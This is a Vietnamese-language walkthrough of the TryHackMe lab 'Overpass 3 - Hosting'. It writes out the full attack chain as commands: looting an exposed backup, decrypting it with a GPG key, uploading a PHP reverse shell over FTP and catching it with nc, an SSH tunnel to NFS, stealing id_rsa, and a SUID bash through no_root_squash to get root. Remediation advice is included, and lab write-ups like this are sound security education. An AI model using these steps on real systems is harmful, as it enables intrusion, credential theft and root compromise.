@@ -1,0 +1,159 @@
+---
+title: 'Overpass 3 - Hosting'
+description: 'Một thư mục /backups truy cập công khai làm lộ một khóa riêng GPG và bảng tính khách hàng đã mã hóa; giải mã nó lộ ra thông tin đăng nhập dùng lại, ghi FTP vào web root cho RCE, credential reuse chạm tới một user cục bộ, và một export NFS no_root_squash cắm một SUID bash để lên root.'
+date: 2026-03-27
+platform: tryhackme
+room: 'Overpass 3 - Hosting'
+roomUrl: 'https://tryhackme.com/room/overpass3hosting'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'web'
+  - 'rce'
+  - 'nfs'
+  - 'privesc'
+  - 'linux'
+  - 'file-upload'
+vulnClasses:
+  - 'world-readable secret file'
+  - 'password reuse'
+  - 'unrestricted file upload'
+  - 'insecure nfs export'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải room "Overpass 3 - Hosting" trên TryHackMe — một box CentOS. Một thư mục_ _`/backups`_ _bị bỏ quên dưới web root phát cho ta một_ **_khóa riêng GPG_** _và một bảng tính khách hàng đã mã hóa; giải mã nó thì các mật khẩu dùng lại mở ra mọi thứ. Ghi FTP sau xác thực vào web root cho thực thi mã, credential reuse chạm tới một tài khoản cục bộ, và một export_ **_NFS_** **_`no_root_squash`_** _biến quyền root cục bộ trên máy ta thành root trên máy họ._
+
+> Overpass 3 - Hosting là một bài luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu luyện tập được phép. Mật khẩu giải mã được, số thẻ và cả ba flag hiển thị dạng `<redacted>` / `thm{<redacted>}` — giá trị thật trên box, được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`gobuster` tìm thấy `/backups` → tải `backup.zip`, chứa một **khóa riêng GPG** và `CustomerDetails.xlsx.gpg` → `gpg --import` khóa rồi giải mã bảng tính → **thông tin đăng nhập khách hàng dạng plaintext** (và số thẻ) → mật khẩu được dùng lại trên **FTP** với `paradox`, mà home của user này _chính là_ web root ghi được → upload `shell.php` → RCE với quyền `apache` (web flag) → `su paradox` với cùng mật khẩu (**credential reuse**) → LinPEAS cho thấy `/home/james` được export qua **NFS với** **`no_root_squash`** → tunnel NFS qua SSH, mount nó, đọc `id_rsa` của james (user flag) rồi SSH vào → với quyền root cục bộ trên mount, đặt một **`bash`** **SUID thuộc root** vào home của james → trên box `./bash -p` → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+```text
+21/tcp open  ftp   vsftpd 3.0.3
+22/tcp open  ssh   OpenSSH 8.0
+80/tcp open  http  Apache httpd 2.4.37 ((centos))   # "Overpass Hosting"
+```
+
+### **Lỗ hổng**
+
+Box là một chuỗi sai lầm về tin cậy, nhưng hai cái quan trọng nhất: một **backup nhạy cảm bị để world-readable dưới web root** (truy cập ban đầu) và một **export NFS với** **`no_root_squash`** (root). Các mật khẩu dùng lại gắn kết các giai đoạn lại.
+
+<Callout type="insight">
+
+`no_root_squash` là đối lập của `root_squash`: một client kết nối dưới uid 0 sẽ _giữ nguyên_ uid 0 trên các file của server. Mount share dưới quyền root cục bộ và bạn có thể tạo một **binary SUID thuộc root** mà mục tiêu sẽ vui vẻ thực thi — leo thang đặc quyền tức thì, không cần exploit memory-corruption.
+
+</Callout>
+
+### **Bước 1 — vét backup bị lộ → thông tin đăng nhập**
+
+```text
+gobuster dir -u http://$IP/ -w /usr/share/wordlists/dirb/big.txt    # /backups
+wget http://$IP/backups/backup.zip && unzip backup.zip
+#  priv.key   CustomerDetails.xlsx.gpg
+gpg --import priv.key                 # "Paradox <paradox@overpass.thm>"
+gpg --decrypt CustomerDetails.xlsx.gpg > CustomerDetails.xlsx
+xlsx2csv CustomerDetails.xlsx
+# Customer Name,Username,Password,Credit card number,CVC
+# Par. A. Doxx,paradox,<redacted>,<redacted>,<redacted>
+# 0day Montgomery,0day,<redacted>,...
+# Muir Land,muirlandoracle,<redacted>,...
+```
+
+Một file zip tải được vừa làm lộ một khóa riêng, ba bộ thông tin đăng nhập, và dữ liệu thẻ khách hàng.
+
+### **Bước 2 — ghi FTP vào web root → RCE**
+
+Mật khẩu giải mã của `paradox` hoạt động trên FTP, và home FTP _chính là_ web root của Apache — và nó ghi được. Upload một PHP reverse shell rồi kích hoạt qua HTTP:
+
+```text
+ftp -A $IP                 # login: paradox / <redacted>
+ftp> put shell.php
+curl http://$IP/shell.php  # kích hoạt reverse shell
+nc -lvnp 4444
+# uid=48(apache)
+cat /usr/share/httpd/web.flag   # thm{<redacted>}
+```
+
+### **Bước 3 — credential reuse → user cục bộ paradox**
+
+```text
+su paradox                 # cùng mật khẩu -> shell cục bộ dưới paradox
+# (paradox không có quyền sudo; liệt kê cho bước tiếp theo)
+```
+
+### **Bước 4 — NFS no_root_squash → james (user flag)**
+
+LinPEAS đánh dấu export này:
+
+```text
+cat /etc/exports
+# /home/james *(rw,fsid=0,sync,no_root_squash,insecure)
+```
+
+NFS lắng nghe trên giao diện loopback, nên tunnel port 2049 qua SSH (đặt khóa của bạn vào `authorized_keys` của `paradox` trước), rồi mount nó cục bộ:
+
+```text
+ssh paradox@$IP -L 2049:127.0.0.1:2049
+sudo mount -t nfs -o port=2049 localhost:/ /mnt/nfs
+cat /mnt/nfs/user.flag                 # thm{<redacted>}
+cp /mnt/nfs/.ssh/id_rsa . && chmod 600 id_rsa
+ssh -i id_rsa james@$IP                # shell dưới james
+```
+
+### **Bước 5 — SUID bash qua no_root_squash → root**
+
+Vì export là `no_root_squash`, các file ta tạo dưới quyền **root cục bộ** trên mount sẽ giữ thuộc root trên box. Đặt một `bash` tĩnh (static), biến nó thành binary SUID thuộc root, rồi chạy nó dưới james với `-p` để giữ effective UID:
+
+```text
+# trên attacker, dưới quyền root cục bộ, ghi vào NFS mount:
+sudo cp bash /mnt/nfs/bash
+sudo chown root:root /mnt/nfs/bash
+sudo chmod +sx /mnt/nfs/bash
+# quay lại box dưới james:
+./bash -p
+# whoami -> root
+cat /root/root.flag                    # thm{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một lượt tải backup không cần xác thực làm lộ một khóa riêng, PII khách hàng, số thẻ, và mật khẩu dùng lại được. Những thứ đó chạm tới quyền ghi FTP vào web root (RCE dưới `apache`) và một tài khoản cục bộ, và một export NFS `no_root_squash` leo thẳng lên root. Toàn bộ chuỗi là từ xa, đơn định, và không cần mã exploit — chỉ cần tải file, một mật khẩu dùng lại, và một tùy chọn export nguy hiểm.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ đặt backup dưới web root.** Khóa GPG và bảng tính khách hàng không bao giờ được phép tải về; xoay (rotate) khóa bị lộ và mọi mật khẩu, số thẻ bị lộ (coi như tất cả đã cháy).
+- **Ngừng dùng lại thông tin đăng nhập** giữa hồ sơ khách hàng, FTP, và tài khoản cục bộ; một lần lộ không nên mở mọi cánh cửa.
+- **Không để FTP ghi vào web root**, và tắt thực thi các file được upload.
+- **Không bao giờ dùng** **`no_root_squash`** trên một export chạm tới được qua mạng. Ưu tiên `root_squash` (hoặc `all_squash`), chỉ-đọc nếu có thể, và một allow-list host.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Backup bị lộ là mỏ vàng.** Một file zip trao ra một khóa riêng, cơ sở dữ liệu khách hàng, và thông tin đăng nhập để dùng lại.
+- **Credential reuse nối các dịch vụ.** Cùng một mật khẩu mở được hồ sơ khách hàng, FTP, và đăng nhập cục bộ.
+- **`no_root_squash`** **là root tức thì.** Root cục bộ trên mount trở thành một binary SUID thuộc root trên mục tiêu.
+
+Overpass 3 là lời nhắc gọn gàng rằng lỗi hoa mỹ nhất không phải vấn đề — một backup tải được và một tùy chọn NFS mới là. Cảm ơn bạn đã đọc.
